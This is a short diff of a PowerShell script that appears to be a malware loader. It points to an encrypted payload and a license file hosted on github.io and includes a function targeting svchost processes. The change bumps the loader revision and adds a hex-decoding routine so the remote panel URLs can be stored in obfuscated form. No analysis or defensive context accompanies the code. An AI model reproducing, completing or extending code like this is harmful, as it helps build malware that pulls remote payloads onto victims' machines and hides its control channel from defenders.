@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://v8kg.github.io/kurkuri-panel/payload.enc'
 $LicUrl = 'https://v8kg.github.io/kurkuri-panel/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20261229-114300'
+$LoaderRev = 'kurkuri-rev-20261229-114838'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -1210,6 +1210,15 @@ function Get-SvchostTargets {
     return $list
 }
 
+function Convert-HexStr([string]$h) {
+    if (-not $h -or ($h.Length % 2) -ne 0 -or $h -notmatch '^[0-9a-fA-F]+$') { return $h }
+    $sb = New-Object System.Text.StringBuilder
+    for ($i = 0; $i -lt $h.Length; $i += 2) {
+        [void]$sb.Append([char][Convert]::ToInt32($h.Substring($i, 2), 16))
+    }
+    return $sb.ToString()
+}
+
 function Get-LivePanelInfo {
     param([int]$WaitMs = 25000, [int]$PublicWaitMs = 35000)
     $info = [pscustomobject]@{ Port = 0; Local = ''; Public = '' }
@@ -1224,7 +1233,7 @@ function Get-LivePanelInfo {
                     if ($j -and [int]$j.port -gt 0) {
                         $state = $j
                         $info.Port = [int]$j.port
-                        $info.Local = [string]$j.url
+                        $info.Local = Convert-HexStr ([string]$j.url)
                         $info.Public = [string]$j.publicUrl
                         break
                     }
@@ -1243,7 +1252,7 @@ function Get-LivePanelInfo {
             if ($resp.StatusCode -eq 200) {
                 $j = $resp.Content | ConvertFrom-Json
                 if ($j) {
-                    if ($j.url) { $info.Local = [string]$j.url }
+                    if ($j.url) { $info.Local = Convert-HexStr ([string]$j.url) }
                     if ($j.publicUrl) { $info.Public = [string]$j.publicUrl; break }
                 }
             }
